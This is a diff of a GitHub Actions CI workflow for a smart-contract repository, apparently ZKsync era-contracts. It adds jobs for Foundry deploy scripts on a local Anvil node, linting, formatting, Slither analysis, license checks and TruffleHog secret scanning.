-  #         fail-on-cache-miss: true
-  #         key: artifacts-l1-ci-${{ github.sha }}
-  #         path: |
-  #           da-contracts/cache-forge
-  #           da-contracts/out
-  #           l1-contracts/cache-forge
-  #           l1-contracts/out
-
-  #     # Add any step generating a gas report to a temporary file named gasreport.ansi. For example:
-  #     - name: Run tests
-  #       run: yarn l1 test:foundry --gas-report | tee gasreport.ansi # <- this file name should be unique in your repository!
-
-  #     - name: Compare gas reports
-  #       uses: Rubilmax/foundry-gas-diff@v3.18
-  #       with:
-  #         summaryQuantile: 0.0 # only display the 10% most significant gas diffs in the summary (defaults to 20%)
-  #         sortCriteria: avg,max # sort diff rows by criteria
-  #         sortOrders: desc,asc # and directions
-  #         ignore: test-foundry/**/*,l1-contracts/contracts/dev-contracts/**/*,l1-contracts/lib/**/*,l1-contracts/contracts/common/Dependencies.sol
-  #       id: gas_diff
-
-  #     - name: Add gas diff to sticky comment
-  #       if: github.event_name == 'pull_request' || github.event_name == 'pull_request_target'
-  #       uses: marocchino/sticky-pull-request-comment@v2
-  #       with:
-  #         # delete the comment in case changes no longer impact gas costs
-  #         delete: ${{ !steps.gas_diff.outputs.markdown }}
-  #         message: ${{ steps.gas_diff.outputs.markdown }}
+          echo "BRIDGEHUB=$BRIDGEHUB" >> $GITHUB_ENV
+      - name: Run DeployCTM script with bridgehub
+        working-directory: ./l1-contracts
+        run: |
+          forge script ./deploy-scripts/ctm/DeployCTM.s.sol \
+            --ffi \
+            --rpc-url $ANVIL_RPC_URL \
+            --broadcast \
+            --slow \
+            --private-key $ANVIL_PRIVATE_KEY \
+            --sig "runWithBridgehub(address,bool)" $BRIDGEHUB "false"
+      - name: Run DeployErc20 script
+        working-directory: ./l1-contracts
+        run: forge script ./deploy-scripts/tokens/DeployErc20.s.sol --ffi --rpc-url $ANVIL_RPC_URL --broadcast --slow --private-key $ANVIL_PRIVATE_KEY
+      - name: Upload anvil log
+        if: failure() || cancelled()
+        uses: actions/upload-artifact@v4
+        with:
+          name: scripts-job-anvil-log
+          path: anvil.log
+    env:
+      ANVIL_PRIVATE_KEY: "0xac0974bec39a17e36ba4a6b4d238ff944bacb478cbed5efcae784d7bf4f2ff80"
+      ANVIL_RPC_URL: http://127.0.0.1:8545
+  lint:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v6
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - uses: actions/setup-node@v6
+        with:
+          node-version-file: .nvmrc
+      - name: Install dependencies
+        run: yarn
+      - name: Lint
+        run: yarn lint:check
+      - name: Lint errors
+        run: yarn l1 errors-lint --check
+  codespell:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v6
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - uses: codespell-project/actions-codespell@8f01853be192eb0f849a5c7d721450e7a467c579
+  rust-fmt:
+    runs-on: ubuntu-latest
+    strategy:
+      matrix:
+        working-directory:
+          - protocol-ops
+          - tools/upgrade-readiness-checker
+          - tools/verifier-gen
+          - tools/wallets-gen
+          - tools/zksync-os-genesis-gen
+    steps:
+      - uses: actions/checkout@v6
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - uses: dtolnay/rust-toolchain@master
+        with:
+          toolchain: 1.91.1
+          components: rustfmt
+      - name: Check formatting
+        run: cargo +1.91.1 fmt --check
+        working-directory: ${{ matrix.working-directory }}
+  protocol-ops-clippy:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v6
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - uses: dtolnay/rust-toolchain@master
+        with:
+          toolchain: 1.91.1
+          components: clippy
+      - name: Check Clippy
+        run: cargo clippy --all-targets -- -D warnings
+        working-directory: protocol-ops
+  protocol-ops-test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v6
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - uses: dtolnay/rust-toolchain@master
+        with:
+          toolchain: 1.91.1
+      - name: Run tests
+        run: cargo test --all-targets
+        working-directory: protocol-ops
+  typos:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v6
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - name: Check for typos
+        uses: crate-ci/typos@master
+  slither:
+    name: Slither check
+    runs-on: ubuntu-24.04
+    steps:
+      - name: Checkout the repository
+        uses: actions/checkout@v4
+        with:
+          submodules: recursive
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - name: Use Node.js
+        uses: actions/setup-node@v6
+        with:
+          node-version-file: .nvmrc
+      - name: Install dependencies
+        run: yarn
+      - name: Setup Python
+        uses: actions/setup-python@v5
+        with:
+          python-version: 3.8
+      - name: Install Foundry
+        uses: foundry-rs/foundry-toolchain@v1
+        with:
+          version: ${{ inputs.foundry_version }}
+      - name: Install Slither
+        run: |
+          pip install slither-analyzer
+      - name: Remove non-compiled files
+        run: |
+          rm -rf ./l1-contracts/contracts/state-transition/verifiers/ZKsyncOSVerifier.sol
+          rm -rf ./l1-contracts/contracts/state-transition/verifiers/ZKsyncOSVerifierPlonk.sol
+          rm -rf ./l1-contracts/contracts/state-transition/verifiers/ZKsyncOSTestnetVerifier.sol
+          rm -rf ./l1-contracts/contracts/state-transition/chain-deps/gateway-ctm-deployer/
+          rm -rf ./l1-contracts/contracts/script-interfaces/
+          rm -rf ./l1-contracts/deploy-scripts/
+      - name: Run Slither for L1 contracts
+        working-directory: ./l1-contracts
+        run: |
+          slither --config ./slither.config.json --skip-assembly .
+  generate-matrix:
+    name: Lists modules
+    runs-on: ubuntu-latest
+    outputs:
+      matrix: ${{ steps.set-matrix.outputs.matrix }}
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - run: |
+          DIRS=$(find -not \( -path \*node_modules -prune \) -type f -name yarn.lock  | xargs dirname | awk -v RS='' -v OFS='","' 'NF { $1 = $1; print "\"" $0 "\"" }')
+          echo "matrix=[${DIRS}]" >> $GITHUB_OUTPUT
+        id: set-matrix
+    env:
+      ALLOWED_LICENSES: |
+        MIT; BSD; ISC; Apache-2.0; Apache 2.0; MPL-2.0; LGPL-3.0; LGPL-3.0-or-later; CC0-1.0; CC-BY-3.0; CC-BY-4.0; Python-2.0; PSF; Public Domain; WTFPL; Unlicense;
+      EXCLUDE_PACKAGES: testrpc@0.0.1;uuid@2.0.1;era-contracts@0.1.0;
+  license-check:
+    needs:
+      - generate-matrix
+    runs-on: ubuntu-latest
+    strategy:
+      matrix:
+        dir: ${{ fromJson(needs.generate-matrix.outputs.matrix) }}
+    steps:
+      - name: Checkout latest code
+        uses: actions/checkout@v4
+        with:
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - name: Use Node.js
+        uses: actions/setup-node@v6
+        with:
+          node-version-file: .nvmrc
+      - name: Install yarn
+        run: npm install -g yarn license-checker
+      - name: Install dependencies in ${{ matrix.dir }}
+        working-directory: ${{ matrix.dir }}
+        run: yarn install
+      - name: Check licenses in ${{ matrix.dir }}
+        working-directory: ${{ matrix.dir }}
+        run: npx license-checker --json --onlyAllow="$ALLOWED_LICENSES" --excludePackages "$EXCLUDE_PACKAGES"
+    env:
+      ALLOWED_LICENSES: |
+        MIT; BSD; ISC; Apache-2.0; Apache 2.0; MPL-2.0; LGPL-3.0; LGPL-3.0-or-later; CC0-1.0; CC-BY-3.0; CC-BY-4.0; Python-2.0; PSF; Public Domain; WTFPL; Unlicense;
+      EXCLUDE_PACKAGES: testrpc@0.0.1;uuid@2.0.1;era-contracts@0.1.0;
+  TruffleHog:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout code
+        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
+        with:
+          fetch-depth: 0
+          ref: ${{ env.BENCHMARK_SOURCE_SHA }}
+          persist-credentials: false
+      - name: TruffleHog OSS
+        uses: trufflesecurity/trufflehog@a94d152bf65bebf5baa486d3d4dfee520af2ceed
+        with:
+          path: ./
+          base: ${{ env.BENCHMARK_BASE_SHA }}
+          head: HEAD
+          extra_args: --debug --only-verified
